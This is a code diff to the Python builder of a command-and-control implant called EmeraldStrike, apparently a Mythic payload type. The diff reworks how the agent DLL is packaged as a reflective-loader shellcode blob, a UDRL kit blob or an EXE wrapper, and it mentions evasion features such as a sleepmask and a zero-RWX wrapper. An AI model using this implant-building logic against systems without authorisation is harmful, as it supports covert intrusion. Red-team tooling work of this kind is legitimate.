@@ -18,10 +18,12 @@ from mythic_container.MythicRPC import *
 
 logger = logging.getLogger("emeraldstrike.builder")
 
-# Shared config renderer + RDI assembler (agent_code/esbuild.py) - single
-# source of truth for config stamping; the same module backs the standalone
-# build.py CLI. Imports cleanly without mythic_container.
-sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent.parent / "agent_code"))
+# Shared config renderer + RDI assembler (build/esbuild.py, package level) -
+# single source of truth for config stamping; the same module backs the
+# standalone CLI (build/build.py). agent_code/ has no esbuild.py or build.py
+# in the v2 layout; the renderer lives one directory up from agent_functions.
+# Imports cleanly without mythic_container.
+sys.path.insert(0, str(pathlib.Path(__file__).resolve().parent.parent / "build"))
 import esbuild
 
 
@@ -104,6 +106,20 @@ class EmeraldStrike(PayloadType):
             group_name="UDRL",
             parameter_type=BuildParameterType.File,
             description="UDRL-VS kit ZIP (loader/ + mask/ with Makefiles and sources)",
+            required=False,
+            hide_conditions=[
+                HideCondition(name="loader_type", operand=HideConditionOperand.NotEQ, value="udrl-vs"),
+            ],
+        ),
+        BuildParameter(
+            # Prebuilt kit loader bin for the udrl-vs shellcode artifact.
+            # The blob is `kit bin || dll` per the CS BEACON_RDLL_GENERATE
+            # contract: loader first, the agent PE appended at the loader's
+            # end - the kit locates the PE purely positionally (no egg).
+            name="udrl_kit",
+            group_name="UDRL",
+            parameter_type=BuildParameterType.File,
+            description="Prebuilt UDRL kit loader bin (ST11 loader/bin/udrl.x64.bin shape). The udrl-vs shellcode artifact is kit_bin || agent_dll. Falls back to the tree default agent_code/loader/bin/udrl.x64.bin when not uploaded.",
             required=False,
             hide_conditions=[
                 HideCondition(name="loader_type", operand=HideConditionOperand.NotEQ, value="udrl-vs"),
@@ -424,6 +440,14 @@ class EmeraldStrike(PayloadType):
                     "(the stage-0 entry is win64 nasm)"
                 )
 
+            if is_udrl and arch != "x64":
+                # The ST11 kit ships an x64 loader only (Stardust.asm x64).
+                raise Exception(
+                    "The udrl-vs loader is x64-only (the kit loader bin is "
+                    "built from x64 PIC asm); choose architecture=x64 or the "
+                    "reflective loader"
+                )
+
             # Build sleepmask COFF if UDRL mode. Must happen before config stamp.
             sleepmask_coff_define = ""
             if is_udrl:
@@ -465,7 +489,7 @@ class EmeraldStrike(PayloadType):
                 logger.info("BOF bootstrap not built; fork-and-run inline_execute disabled")
 
             # Render the stamped config.h through the shared renderer
-            # (agent_code/esbuild.py + templates/config.h.j2) — same
+            # (build/esbuild.py + agent_code/templates/config.h.j2) — same
             # jinja2+pydantic pipeline as the standalone build.py CLI.
             cfg = self._esbuild_config(
                 c2_profile_name, c2_params, blob_provision, selected_cmds, loader_type,
@@ -536,50 +560,56 @@ class EmeraldStrike(PayloadType):
                 StepSuccess=True,
             ))
 
-            if is_udrl:
-                # UDRL mode: read compiled DLL and link with UDRL kit
-                dll_path = os.path.join(dst_path, "bin", f"emeraldstrike.{arch}.dll")
-                with open(dll_path, "rb") as f:
-                    dll_bytes = f.read()
+            # ── Artifact shapes (P2 spec) ──────────────────────────────────
+            # Every shape starts from the compiled agent DLL:
+            #   dll   -> the DLL itself (no wrapper, no bootstrap, no kit)
+            #   bin   -> reflective: bootstrap || 16-byte descriptor || XOR(dll)
+            #            udrl-vs:   kit bin || dll (CS BEACON_RDLL_GENERATE
+            #            contract: loader first, PE appended at the loader's
+            #            end, located purely positionally - no egg)
+            #   exe   -> the zero-RWX PE wrapper around the bin blob
+            #            (build_wrapper_c; NOT a P2 gate, kept callable)
+            dll_path = os.path.join(dst_path, "bin", f"emeraldstrike.{arch}.dll")
+            with open(dll_path, "rb") as f:
+                dll_bytes = f.read()
 
-                udrl_result = await self._link_with_udrl_vs(dll_bytes, arch, agent_build_path)
-                if udrl_result is None:
-                    resp.status = BuildStatus.Error
-                    resp.build_message = "UDRL-VS linking failed"
-                    await SendMythicRPCPayloadUpdatebuildStep(MythicRPCPayloadUpdateBuildStepMessage(
-                        PayloadUUID=self.uuid,
-                        StepName="Wrapping",
-                        StepStdout="UDRL-VS linking failed",
-                        StepSuccess=False,
-                    ))
-                    return resp
+            if output_type == "dll":
+                # The plain DLL artifact: the v2 agent's DllMain drives the
+                # beacon protocol as soon as a host loader maps the image
+                # (harness LoadLibrary, migrate, sRDI), so no stage-0 logic
+                # is needed on this path.
+                resp.payload = dll_bytes
+                resp.build_message = f"EmeraldStrike {arch} DLL: {len(dll_bytes)} bytes"
 
-                if output_type in ("exe", "dll"):
-                    wrapped = await self._wrap_in_pe(udrl_result, output_type, arch, agent_build_path, debug)
+            elif is_udrl:
+                kit_bin = await self._resolve_udrl_kit_bin(arch)
+                blob = kit_bin + dll_bytes
+                logger.info(
+                    f"UDRL-VS blob: {len(kit_bin)} kit + {len(dll_bytes)} DLL "
+                    f"= {len(blob)} bytes"
+                )
+
+                if output_type == "exe":
+                    wrapped = await self._wrap_in_pe(blob, "exe", arch, agent_build_path, debug)
                     if wrapped is None:
                         resp.status = BuildStatus.Error
-                        resp.build_message = "UDRL PE wrapping failed"
+                        resp.build_message = "UDRL-VS PE wrapping failed"
                         await SendMythicRPCPayloadUpdatebuildStep(MythicRPCPayloadUpdateBuildStepMessage(
                             PayloadUUID=self.uuid,
                             StepName="Wrapping",
-                            StepStdout="UDRL PE wrapping failed",
+                            StepStdout="UDRL-VS PE wrapping failed",
                             StepSuccess=False,
                         ))
                         return resp
                     resp.payload = wrapped
-                    resp.build_message = f"EmeraldStrike {arch} UDRL-VS {output_type}: {len(wrapped)} bytes"
+                    resp.build_message = f"EmeraldStrike {arch} UDRL-VS exe: {len(wrapped)} bytes"
                 else:
-                    resp.payload = udrl_result
-                    resp.build_message = f"EmeraldStrike {arch} UDRL-VS shellcode: {len(udrl_result)} bytes"
+                    resp.payload = blob
+                    resp.build_message = f"EmeraldStrike {arch} UDRL-VS shellcode: {len(blob)} bytes"
 
             else:
-                # Reflective mode (default): read the compiled DLL, build the
-                # RDI stage-0 bootstrap and assemble
-                # `bootstrap || descriptor || xor(dll)` via esbuild.
-                dll_path = os.path.join(dst_path, "bin", f"emeraldstrike.{arch}.dll")
-                with open(dll_path, "rb") as f:
-                    dll_bytes = f.read()
-
+                # Reflective mode (default): build the RDI stage-0 bootstrap
+                # and assemble `bootstrap || descriptor || xor(dll)`.
                 bootstrap = await self._build_rdi_bootstrap(arch, dst_path)
                 if bootstrap is None:
                     resp.status = BuildStatus.Error
@@ -599,8 +629,8 @@ class EmeraldStrike(PayloadType):
                     f"XOR'd DLL = {len(rdi_blob)} bytes"
                 )
 
-                if output_type in ("exe", "dll"):
-                    wrapped = await self._wrap_in_pe(rdi_blob, output_type, arch, agent_build_path, debug)
+                if output_type == "exe":
+                    wrapped = await self._wrap_in_pe(rdi_blob, "exe", arch, agent_build_path, debug)
                     if wrapped is None:
                         resp.status = BuildStatus.Error
                         resp.build_message = "RDI PE wrapping failed"
@@ -612,7 +642,7 @@ class EmeraldStrike(PayloadType):
                         ))
                         return resp
                     resp.payload = wrapped
-                    resp.build_message = f"EmeraldStrike {arch} reflective {output_type}: {len(wrapped)} bytes"
+                    resp.build_message = f"EmeraldStrike {arch} reflective exe: {len(wrapped)} bytes"
                 else:
                     resp.payload = rdi_blob
                     resp.build_message = f"EmeraldStrike {arch} reflective RDI blob: {len(rdi_blob)} bytes"
@@ -843,9 +873,19 @@ class EmeraldStrike(PayloadType):
 
         src = os.path.join(build_path, "src", "loader", "rdi_main.cc")
         asm = os.path.join(build_path, "src", "loader", "rdi_entry.asm")
-        if not os.path.exists(src) or not os.path.exists(asm):
-            logger.error("RDI bootstrap sources missing (src/loader/rdi_main.cc, rdi_entry.asm)")
-            return None
+        ld = os.path.join(build_path, "scripts", "linker_rdi.ld")
+        missing = [p for p in (src, asm, ld) if not os.path.exists(p)]
+        if missing:
+            # The bootstrap (src/loader/, scripts/linker_rdi.ld) is owned by
+            # the W1 workstream and may not have landed yet. Fail cleanly and
+            # point at the dll artifact, which needs no bootstrap.
+            raise Exception(
+                "RDI bootstrap not built yet: missing "
+                + ", ".join(os.path.relpath(p, build_path) for p in missing)
+                + ". The reflective shellcode artifact needs the stage-0 "
+                "bootstrap; build output_type=dll until the W1 bootstrap "
+                "sources land."
+            )
 
         os.makedirs(os.path.join(build_path, "bin", "obj"), exist_ok=True)
         obj_main = os.path.join(build_path, "bin", "obj", f"rdi_main.{arch}.obj")
@@ -1168,64 +1208,60 @@ class EmeraldStrike(PayloadType):
         with open(mask_coff, "rb") as f:
             return f.read()
 
-    async def _link_with_udrl_vs(self, dll_bytes, arch, build_path):
-        # Kit should already be extracted by _build_sleepmask_coff; if not, extract now
-        kit_dir = os.path.join(build_path, "udrl_vs")
-        loader_dir = os.path.join(kit_dir, "loader")
-        if not os.path.isdir(loader_dir):
-            kit_root, loader_dir, _ = await self._extract_udrl_kit(build_path)
-            if not loader_dir:
-                logger.error("No loader/ directory found in UDRL kit")
-                return None
+    async def _resolve_udrl_kit_bin(self, arch):
+        """Resolve the UDRL kit loader bin for the shellcode artifact.
 
-        os.makedirs(os.path.join(loader_dir, "bin", "obj"), exist_ok=True)
+        The udrl-vs blob is `kit bin || dll` per the CS BEACON_RDLL_GENERATE
+        contract: the loader shellcode comes first and the agent PE is
+        appended at the loader's end; the kit locates the PE purely
+        positionally (StRipStart/StRipEnd), so there is NO egg or padding.
 
-        # Build the UDRL loader as PIC shellcode
-        is_debug = self.get_parameter("debug")
-        loader_target = "debug" if is_debug else arch
-        make_proc = await asyncio.create_subprocess_exec(
-            "make", loader_target,
-            cwd=loader_dir, env=_make_env(),
-            stdout=asyncio.subprocess.PIPE,
-            stderr=asyncio.subprocess.PIPE,
+        Sources, in order:
+          1. the `udrl_kit` Mythic file parameter (a prebuilt loader .bin,
+             the ST11 kit's loader/bin/udrl.x64.bin shape),
+          2. the tree default `<agent_code>/loader/bin/udrl.x64.bin`
+             (drop the ST11 loader bin there to use it without uploading).
+
+        A missing kit raises a clean builder error naming the parameter.
+        """
+        # 1. The udrl_kit file parameter (agent file id or a local path when
+        #    running outside a full Mythic container, e.g. the dev harness).
+        kit_file_id = None
+        try:
+            kit_file_id = self.get_parameter("udrl_kit")
+        except Exception:
+            kit_file_id = None
+
+        if kit_file_id:
+            if os.path.isfile(kit_file_id):
+                with open(kit_file_id, "rb") as f:
+                    data = f.read()
+                logger.info(f"UDRL kit bin from local path: {kit_file_id} ({len(data)} bytes)")
+                return data
+            kit_resp = await SendMythicRPCFileGetContent(MythicRPCFileGetContentMessage(
+                AgentFileID=kit_file_id,
+            ))
+            if not kit_resp.Success:
+                raise Exception(f"Failed to fetch udrl_kit file: {kit_resp.Error}")
+            if not kit_resp.Content:
+                raise Exception("udrl_kit file parameter is set but empty")
+            logger.info(f"UDRL kit bin from file parameter: {len(kit_resp.Content)} bytes")
+            return kit_resp.Content
+
+        # 2. Tree default (ST11 loader/bin/udrl.x64.bin shape).
+        default_bin = os.path.join(str(self.agent_code_path), "loader", "bin",
+                                   f"udrl.{arch}.bin")
+        if os.path.isfile(default_bin):
+            with open(default_bin, "rb") as f:
+                data = f.read()
+            logger.info(f"UDRL kit bin from tree default: {default_bin} ({len(data)} bytes)")
+            return data
+
+        raise Exception(
+            "udrl-vs loader requires a kit bin: upload one via the 'udrl_kit' "
+            "file parameter or place the kit loader at "
+            f"agent_code/loader/bin/udrl.{arch}.bin (ST11 loader/bin shape)"
         )
-        make_stdout, make_stderr = await _run_with_timeout(make_proc, 120, "UDRL loader compile")
-        if make_proc.returncode != 0:
-            logger.error(f"UDRL loader compile failed:\n{make_stdout.decode(errors='replace')}\n{make_stderr.decode(errors='replace')}")
-            return None
-
-        loader_bin = None
-        bin_dir = os.path.join(loader_dir, "bin")
-        for f in os.listdir(bin_dir):
-            if f.endswith(f".{arch}.bin"):
-                loader_bin = os.path.join(bin_dir, f)
-                break
-        if not loader_bin:
-            logger.error(f"UDRL loader produced no .{arch}.bin in {bin_dir}")
-            return None
-
-        with open(loader_bin, "rb") as f:
-            loader_sc = f.read()
-
-        combined = loader_sc + dll_bytes
-
-        # Pad to next page boundary and mark end with egg for cleanup size detection
-        # Egg: 0xAB 0xCD 0xEF 0xAB 0xCD 0xEF (same as CS CNA pattern)
-        EGG = b"\xab\xcd\xef\xab\xcd\xef"
-        combined_sz = len(combined)
-        page_size = 0x1000
-        combined_sz_rounded = ((combined_sz + page_size - 1) // page_size) * page_size
-        padding = combined_sz_rounded - combined_sz - len(EGG)
-        if padding < 0:
-            combined_sz_rounded += page_size
-            padding = combined_sz_rounded - combined_sz - len(EGG)
-
-        result = combined + (b"\x00" * padding) + EGG
-        logger.info(
-            f"UDRL linked: {len(loader_sc)} loader + {len(dll_bytes)} DLL"
-            f" + {padding} pad + {len(EGG)} egg = {len(result)} bytes (page-aligned)"
-        )
-        return result
 
     def _wrap_shellcode_in_dll_stub(self, shellcode, arch):
         import subprocess
